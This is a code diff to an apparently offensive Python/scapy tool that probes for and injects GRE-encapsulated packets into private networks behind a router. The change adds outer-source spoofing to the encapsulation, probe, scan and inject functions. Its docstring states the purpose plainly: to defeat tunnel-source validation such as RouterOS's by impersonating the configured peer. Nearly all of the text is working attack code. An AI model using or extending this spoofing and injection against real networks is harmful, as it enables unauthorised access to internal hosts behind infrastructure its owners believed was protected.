@@ -37,13 +37,19 @@ sys.path.append("..")
 GRE_PROTO = 47
 
 
-def encapsulate(target_ip, inner_pkt, key=None, seqnum=None, ttl=64):
+def encapsulate(target_ip, inner_pkt, key=None, seqnum=None, ttl=64, outer_src=None):
     """Wrap an inner IP packet in GRE addressed to ``target_ip``.
 
     ``inner_pkt`` is a scapy packet starting at the IP layer (the inner payload).
     If ``key`` is given the GRE key-present bit is set and the 32-bit key carried
     (RFC 2890); ``seqnum`` likewise sets the sequence-number field. Returns the
     full outer-IP/GRE/inner packet, ready to ``send()`` at L3.
+
+    ``outer_src`` spoofs the outer IPv4 source. Endpoints that validate the
+    tunnel source (e.g. RouterOS, which decapsulates only from the configured
+    peer) ignore GRE from anyone else; setting ``outer_src`` to the configured
+    peer's address defeats that while the inner source still routes the reply
+    back to us. Left unset, the kernel uses the interface address as before.
     """
     gre = GRE()
     if key is not None:
@@ -52,10 +58,14 @@ def encapsulate(target_ip, inner_pkt, key=None, seqnum=None, ttl=64):
     if seqnum is not None:
         gre.seqnum_present = 1
         gre.sequence_number = int(seqnum)
-    return IP(dst=target_ip, ttl=ttl, proto=GRE_PROTO) / gre / inner_pkt
+    outer = IP(dst=target_ip, ttl=ttl, proto=GRE_PROTO)
+    if outer_src is not None:
+        outer.src = outer_src
+    return outer / gre / inner_pkt
 
 
-def build_icmp_probe(target_ip, inner_src, inner_dst, key=None, ident=None, seq=0):
+def build_icmp_probe(target_ip, inner_src, inner_dst, key=None, ident=None, seq=0,
+                     outer_src=None):
     """Craft a GRE-encapsulated ICMP echo request for scanning ``target_ip``.
 
     The inner packet is ``IP(src=inner_src, dst=inner_dst)/ICMP(echo)``. Set
@@ -67,7 +77,7 @@ def build_icmp_probe(target_ip, inner_src, inner_dst, key=None, ident=None, seq=
     if ident is None:
         ident = random.randint(0, 0xFFFF)
     inner = IP(src=inner_src, dst=inner_dst) / ICMP(type=8, id=ident, seq=seq)
-    pkt = encapsulate(target_ip, inner, key=key)
+    pkt = encapsulate(target_ip, inner, key=key, outer_src=outer_src)
     return pkt, ident
 
 
@@ -142,7 +152,7 @@ def _send(pkt, iface, count=1):
 
 
 def scan(target_ip, inner_targets, iface, inner_src=None, keys=None,
-         timeout=2.0, progress=None):
+         timeout=2.0, progress=None, outer_src=None):
     """Test whether ``target_ip`` decapsulates unvalidated GRE and routes inward.
 
     For each inner target (and each candidate key, ``None`` meaning no key) send
@@ -166,7 +176,8 @@ def scan(target_ip, inner_targets, iface, inner_src=None, keys=None,
     sent = []  # (inner_target, key, ident)
     for inner_dst in inner_targets:
         for key in keys:
-            pkt, ident = build_icmp_probe(target_ip, src, inner_dst, key=key)
+            pkt, ident = build_icmp_probe(target_ip, src, inner_dst, key=key,
+                                          outer_src=outer_src)
             _send(pkt, iface, count=2)
             sent.append((inner_dst, key, ident))
 
@@ -220,7 +231,7 @@ def build_icmp_inner(inner_src, inner_dst, ident=None, seq=0, payload=b''):
 
 
 def inject(target_ip, inner_src, inner_dst, iface, key=None, count=3,
-           interval=0.3, listen=0.0, progress=None):
+           interval=0.3, listen=0.0, progress=None, outer_src=None):
     """Inject a GRE-encapsulated ICMP echo into the network behind ``target_ip``.
 
     Sends ``count`` encapsulated echo requests ``IP(inner_src -> inner_dst)`` to
@@ -244,7 +255,7 @@ def inject(target_ip, inner_src, inner_dst, iface, key=None, count=3,
     sent = 0
     for seq in range(count):
         inner, _ = build_icmp_inner(inner_src, inner_dst, ident=ident, seq=seq)
-        pkt = encapsulate(target_ip, inner, key=key)
+        pkt = encapsulate(target_ip, inner, key=key, outer_src=outer_src)
         _send(pkt, iface, count=1)
         sent += 1
         if progress:
